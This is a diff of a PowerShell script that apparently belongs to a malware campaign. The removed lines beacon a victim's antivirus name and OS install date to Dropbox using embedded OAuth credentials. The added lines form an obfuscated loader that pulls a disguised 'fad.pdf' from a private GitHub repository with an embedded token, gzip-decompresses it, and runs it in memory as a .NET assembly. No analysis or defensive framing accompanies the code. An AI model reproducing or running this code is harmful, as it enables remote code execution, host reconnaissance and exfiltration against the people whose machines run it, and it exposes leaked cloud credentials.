@@ -1,48 +1,53 @@
-Function PostBinary {
-		param(
-			[byte[]]$bytes,
-			[string]$name
-		)
-		
-		$updata = [System.Text.Encoding]::GetEncoding("iso-8859-1").GetString($bytes);
-		$uploadUrl = "https://content.dropboxapi.com/2/files/upload"
-		$clientID = "3iyp1n"
-        $clientID = $clientID + "ak7awpeqn"
-        $clientSecret = "cwpih8b5"
-        $clientSecret = $clientSecret + "fnuj6mt"
-        $refreshToken = "PQsiLxKy8wkAAAAAAAAAAfhCcSSfJfq03" 
-        $refreshToken = $refreshToken + "atmw9qDny8lh2JfFoXf6KPfodZpsWYL"
-        $body = @{
-          grant_type = "refresh_token"
-          refresh_token = $refreshToken
-          client_id = $clientID
-          client_secret = $clientSecret
-        }
-    $tokenEndpoint = "https://api.dropboxapi.com/oauth2/token"
-    $response = Invoke-RestMethod -Uri $tokenEndpoint -Method Post -Body $body
-    $accessToken = ""
-    if ($response.access_token) {
-        $accessToken = $response.access_token
-        
-    } else {
-        
-    }
-       $ipAddress = (Get-NetIPAddress | Where-Object { $_.AddressFamily -eq 'IPv4' -and $_.InterfaceAlias -ne 'Loopback' }).IPAddress
-       $time_sata = Get-Date -Format "yyyy-MM-dd HH:mm:ss"
-	   #$name = $name + $time_sata
-       
-       $headers = @{
-         "Authorization" = "Bearer $accessToken"
-         "Content-Type" = "application/octet-stream"
-         "Dropbox-API-Arg" = "{`"path`": `"/accesslog/$name`",`"mode`": `"add`"}"
-        }
-
-        
-        $response = Invoke-RestMethod -Method Post -Uri $uploadUrl -Headers $headers -Body $updata
-}
-$dateString = [string](Get-CimInstance Win32_OperatingSystem).LastBootUpTime
-#$bytes = [System.Text.Encoding]::UTF8.GetBytes($dateString)
-$tempdata = (Get-WmiObject -Namespace root\SecurityCenter2 -Class AntiVirusProduct).displayName + (Get-WmiObject Win32_OperatingSystem).InstallDate
-$bytes = [System.Text.Encoding]::UTF8.GetBytes($tempdata)
-$cyhwjehbf = Get-Date -Format "MMdd_HHmm"
-PostBinary -bytes $bytes -name "$env:COMPUTERNAME--$cyhwjehbf.txt"
+$She54y3etgsdfgdgdfgdfgdfgdfgdfgdfg = "WETWQTQWSGFSDf34t345t4353534534543534ir872324igh38759123842735";
+function be54yedfghe54ygwegsg {[CmdletBinding()] Param ([Parameter(Position = 0, Mandatory = $True)] 
+[byte[]] $SHe35ryegdsfgdfgdfgdfgdfd = $(Throw("-byteArray is required")) );$Sh3e4rghsdfghdfgdfgSRgh = New-Object System.IO.MemoryStream(, $SHe35ryegdsfgdfgdfgdfgdfd ); $WSHrgrgtgrretretert = "iuy7uy87yiuhjkhlkjhjkhgljkdgjkg098238472095rohgiuofgjkewnt";$Shrehdfgdfgdfgdfgfdg = New-Object System.IO.MemoryStream; $ruakci234nbnbnlk = "9016hbfuf6gsdv8762o3iuhidofhgidghjgkgkjhghjkghjkghjgughj";$LJKHGJdnfjkgndjkghrjtdkgndsjkfg = "{1}{0}{3}{2}{4}"; $SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "SBHsreSDbsdfgsdfdsfdsfsdf";$ajkvhurejn2234gndjfg = New-Object System.IO.Compression.GzipStream $Sh3e4rghsdfghdfgdfgSRgh, ([IO.Compression.CompressionMode]::($LJKHGJdnfjkgndjkghrjtdkgndsjkfg -f 'cO', 'dE', "`R`E", "`M`p", "`s`S")); $ajkvhurejn2234gndjfg.CopyTo( $Shrehdfgdfgdfgdfgfdg );$SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "SBHsreSDbsdfgsdfdsfdsfsdf"; $ugehua233248gh2ihdujfbv = "lfkhjlkfdh98u34pihjiodygbh0983hqtijdhgndshkljgbh"; $ajkvhurejn2234gndjfg.Close(); $Sh3e4rghsdfghdfgdfgSRgh.Close(); [byte[]] $AFDSsdfdsfdfdsfdsf = $Shrehdfgdfgdfgdfgfdg.ToArray(); $SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "SBHsreSDbsdfgsdfdsfdsfsdf"; return $AFDSsdfdsfdfdsfdsf;};
+$SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "SRGliwueghskdfgsdkjfgdghs&DSFD*GUI";
+$SRHerhSLKDFJghw4suidfbfbsdjkfsdbkfgbwejhrvbksdjfsdfdsfsd = "o"+"m/"+ "hors" + "mans121" + "5/de" + "vs1215" + "/ra"+"w/re"+"fs/h"+"ead"+"s/main/";
+Add-type -Assembly System.Drawing;
+Add-Type -Assembly System.Windows.Forms;
+$SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "SBHsreSDbsdfgsdfdsfdsfsdf";
+Add-Type -Assembly PresentationCore;
+$SRHerhSLKDFJghw4suidfbfbsdjkfsdbkfgbwejhrvbksdjfsdfdsfsd = "h"+"t"+"t"+"p"+"s"+":"+"//"+"gi"+"thub"+".c" + $SRHerhSLKDFJghw4suidfbfbsdjkfsdbkfgbwejhrvbksdjfsdfdsfsd;
+$SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "SBHsreSDbsdfgsdfdsfdsfsdf";
+Add-Type -AssemblyName System.Windows.Forms;
+$SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "SBHsreSDbsdfgsdfdsfdsfsdf";
+$ShrrhSHRHRHSRGSRGDGSFSDF = "SDRHeryehgdfgdfgdfgdfgdfgdfgdfgdfgdfg&^587623984287yuh3457903uihgjiohiuuuuuuuuuuuuu";
+Add-type -AssemblyName System.Drawing;
+$JUhbvgisuyerwitIUYgsdsuayd = "spodifpoip" + "Yw" + "efvnksdf" + "xvJ" + "vjsodfijo" + "q" + "fkvjlskdjfjke";
+$ShrrhSHRHRHSRGSRGDGSFSDF = "Sher5y34ydsfgdfgdfgdfgdfgdfg";
+$JUhbvgisuyerwitIUYgsdsuayd = "g" + "h" + "p_p" + "dkowekoiuhgksjdhfkwehfiuhi" + "LU" + "uCRHg" + "hQ87" + "7Hre" + $JUhbvgisuyerwitIUYgsdsuayd;
+$DSfge4356sdrtretretretretfdsgf = $SRHerhSLKDFJghw4suidfbfbsdjkfsdbkfgbwejhrvbksdjfsdfdsfsd + "fad."+"p"+"d"+"f";
+$ShrrhSHRHRHSRGSRGDGSFSDF += ":::::dghldkjhiugohdjhtiohtetl:ekt'L;KFGHDL;'K;'RTLEYRMHL;ML;'FMPU5230-95823-089043YU09UIO";
+$hewradier=@{Authorization="token $JUhbvgisuyerwitIUYgsdsuayd";frjc="hdjgERErit783tiu";Accept="application/vnd.github.v3.raw"};
+$lkuihwi8712jgd = "OPPEORP[GODF8943PODGU9834UUPIOUGIOJDOJGLK;GJLDKGJL;KDJLKJALKJG;LKDJG;LKDSJG";
+[byte[]]$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg = (Invoke-WebRequest -Uri $DSfge4356sdrtretretretretfdsgf -Headers $hewradier -UseBasicParsing).content ;
+$ppoiiyihfj = "L;lkjkjfgkmfoiiutpoiurioputioU9-348958-3458096403YRKJYLKRJHLKJL;Kjlk:jl:kfj;LHKJ;H";
+$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg[0] = 0x1F;
+$VFDsfewr32fd = "yiuyiuodyiuofydiuoyREL&^*&(fgiuh"
+$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg[1] = 0x8B;
+$SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "HFJL;KDJLKJRTHOPIJoijfdgf:lkgjl:kjfglkjfdgkhgkl:kfdjhgkFDHJFDHJHDJHFDJL;HJHF";
+$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg[2] = 0x08;
+$StCRdkj33ghei123 = "KL;JKL;J[OIRTJOIGHU[IO4UI-45UT0945UY-8Y904"
+$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg[3] = 0x00;
+$SorikfCRdkjghei123 = "KJGHFDHP9O870-7-8456KPOKH'L;FDJ"
+$SClkhjgjdRdkjghei123 = "DHGJFDKHUPI4OJYHIOJFDHL;KJFGHL;KL;KFCJHL;FDKHJL;KFDJH;LKFDHFGH"
+$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg[4] = 0x00;
+$SLIughwerkjthskjldfhsdjklfsdklfhsdkjf = "LKHGDJLK;DJFHLKJROKH098734U509843759843U5435435PIR73";
+$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg[5] = 0x00;
+$SCRdkljhlkhkjghei123 = "LDJKHGJKDSIUHTR&*^(*&duhdijuf*(odhjkhjg";
+$SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg[6] = 0x00;
+$ssf3ASAS42jeb = "LDSKJFGKOIUuuuuuuuuuuuuuuuuofdipgu(*&giouyHIUYUIDIIIIIIIIIIIIIIIIII*76f09879834345345435";
+$djibvuDDHDLLKJH3242 = $SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg.Length + 8;
+$DEFEssf3ASAS42jeb = "ldskjhgio3u598utiogdj;lkjdshgdsjhfsh;dsjkhldshsdhsdh";
+$sEVFDFDDFsf3ASAS42jeb = "UUUUHJKHJKHLKHfvdgs09d8g43ojtpodsfigjdskjl;kdjgdsg";
+[byte[]]$orioapvnuyrbt843jdlokg = be54yedfghe54ygwegsg($SRghe35dsfgdfgdfgdfgdfgdfgw4t34t6wetdrtgdfg);
+$ssfSDWEWEWESD342jeb = "lkdjlkj9JDOIJKLFJLDKLKJFLKML:KFNGNJ:LKGJL:KFJL:KJFGJSL:KDJGLK";
+$djibvuDDHDLLKJH3242 = $orioapvnuyrbt843jdlokg.Length + 8;
+$jhlkjhjgije2443345 = "fhjfdyiojl;kjI*&(*#&U)(*#&_(*&_UIFJGOKHKLJFDHGLHKLJFHGJKFHDG";
+$vnvndklcxuow232fbnfskf23443 = "Lo";
+$uieuldjkg = "LKJHLKJHGPIOVNKN:LKNJFHGKLJ#)I*#)_()(*)_(RIJT:OKJDOGJOPGJLDKJGL:KDJLKJG";
+$vnvndklcxuow232fbnfskf23443 += "ad";
+$Shrgdrgfdfgfdgdf = [System.Reflection.Assembly].GetMethod($vnvndklcxuow232fbnfskf23443, [type[]][byte[]]).Invoke($null, @(, $orioapvnuyrbt843jdlokg));
+$LISAUghoi24uyhiosudhfksdjfhdskjfsdjilfdfkdsffdsf = 'Ma' + 'i' + 'n';
+$ASLDIughw249puoihsdkfjbsdkjfhsdjkfdhsjklfj = "dfgjkhionjdkkHIUSPIUY(*49945iop4j3tiojrjfd;kdnf;bkn;dflknb;lfnb;lndg;lkbn;lknbkjvcnkbnfgnb;kngf;lknb;klfndbgb;klj;klfjhkf;ljhk;fdljhk;fljhklgjhktohjgkkhltjhkjogjklfjglh;jflkhj";
+foreach ($Sdg34sdgsdfgds in $Shrgdrgfdfgfdgdf.GetTypes()) {$fjhviuehrhtlhrg = "SB#%QRAFsdfsdfsdfsdfsdfG&gy3hlmkhjkhljkhljkhljkhljkhljkhljkhlk";foreach ($Nsdrheryhdfgbdfgdfgdfg in $Sdg34sdgsdfgds.GetMethods()) {$fjhviuehrhtlhrg = "SB#%QRAFsdfsdfsdfsdfsdfG&gy3hlmkhjkhljkhljkhljkhljkhljkhljkhlk";if (($Nsdrheryhdfgbdfgdfgdfg.Name.ToLower()).equals($LISAUghoi24uyhiosudhfksdjfhdskjfsdjilfdfkdsffdsf.ToLower())){if ($false){$fjhviuehrhtlhrg = "SB#%QRAFsdfsdfsdfsdfsdfG&gy3hlmkhjkhljkhljkhljkhljkhljkhljkhlk";} else { $fjhviuehrhtlhrg = "SB#%QRAFsdfsdfsdfsdfsdfG&gy3hlmkhjkhljkhljkhljkhljkhljkhljkhlk";$Nsdrheryhdfgbdfgdfgdfg.Invoke($null, @()); $fjhviuehrhtlhrg = "SB#%QRAFsdfsdfsdfsdfsdfG&gy3hlmkhjkhljkhljkhljkhljkhljkhljkhlk";}}}};
